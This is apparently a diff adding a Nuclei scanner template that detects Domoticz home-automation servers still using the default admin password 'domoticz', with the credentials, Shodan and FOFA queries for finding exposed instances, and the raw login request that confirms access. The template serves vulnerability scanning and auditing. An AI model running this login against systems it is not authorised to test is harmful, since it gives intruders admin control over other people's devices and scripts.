@@ -1,0 +1,55 @@
+id: domoticz-default-login
+
+info:
+  name: Domoticz - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    Domoticz 2023.1 to 2025.2 contains a default login caused by the database setup creating the admin user with the password domoticz and only logging a warning when it is not changed, letting remote attackers sign in as admin and control devices, scripts and settings.
+  reference:
+    - https://github.com/domoticz/domoticz/blob/2025.2/main/SQLHelper.cpp
+    - https://github.com/domoticz/domoticz/blob/2025.2/SECURITY_SETUP.md
+    - https://github.com/domoticz/domoticz/issues/6601
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+    cpe: cpe:2.3:a:domoticz:domoticz:*:*:*:*:*:*:*:*
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: domoticz
+    product: domoticz
+    shodan-query:
+      - http.favicon.hash:90680708
+      - http.favicon.hash:1786752597
+    fofa-query:
+      - icon_hash="90680708"
+      - icon_hash="1786752597"
+  tags: domoticz,default-login,iot
+
+variables:
+  username: "admin"
+  password: "domoticz"
+
+http:
+  - raw:
+      - |
+        POST /json.htm?type=command&param=logincheck HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        username={{url_encode(base64(username))}}&password={{md5(password)}}&rememberme=false
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains_all(body, "logincheck", "status", "admin")'
+          - 'contains(to_lower(header), "dmzsid=")'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
+# digest: 4b0a00483046022100df09e62eb17952e49e7f1c574aa2f7c1aa3df9a3efbe8b1fa95c2d31907c3747022100bef6e4f5503246fd5bfe8303d60dab589b6320b587f24716892b7ddada5da371:922c64590222798bb761d5b6d8e72950
